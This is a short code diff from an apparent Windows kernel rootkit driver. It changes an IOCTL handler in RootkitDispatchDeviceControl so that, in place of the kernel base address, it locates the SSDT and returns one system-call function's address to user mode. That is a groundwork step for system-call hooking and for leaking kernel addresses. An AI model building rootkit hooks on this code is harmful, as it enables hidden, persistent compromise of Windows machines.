@@ -49,7 +49,7 @@ NTSTATUS RootkitDispatchDeviceControl(PDEVICE_OBJECT DeviceObject, PIRP Irp)
     UNREFERENCED_PARAMETER(DeviceObject);
     PIO_STACK_LOCATION ioStack = IoGetCurrentIrpStackLocation(Irp);
     NTSTATUS status = STATUS_SUCCESS;
-    ULONG64 kernelBase;
+    ULONG64 SsdtBase, funaddress;
 
     ULONG ioControlCode = ioStack->Parameters.DeviceIoControl.IoControlCode;
     PVOID buffer = Irp->AssociatedIrp.SystemBuffer;
@@ -70,11 +70,12 @@ NTSTATUS RootkitDispatchDeviceControl(PDEVICE_OBJECT DeviceObject, PIRP Irp)
         break;
 
     case IOCTL_TEST:
-        if (ioStack->Parameters.DeviceIoControl.OutputBufferLength >= sizeof(kernelBase)) {
+        if (ioStack->Parameters.DeviceIoControl.OutputBufferLength >= sizeof(SsdtBase)) {
            
-           GetKernelBase(NULL, (PVOID)&kernelBase);
-            RtlCopyMemory(buffer, &kernelBase, sizeof(kernelBase));
-            Irp->IoStatus.Information = sizeof(kernelBase);
+           GetSsdtBase(&SsdtBase);
+           GetSSDTFunctionAddress(2, SsdtBase, &funaddress);
+            RtlCopyMemory(buffer, &funaddress, sizeof(funaddress));
+            Irp->IoStatus.Information = sizeof(funaddress);
             status = STATUS_SUCCESS;
         }
         else {
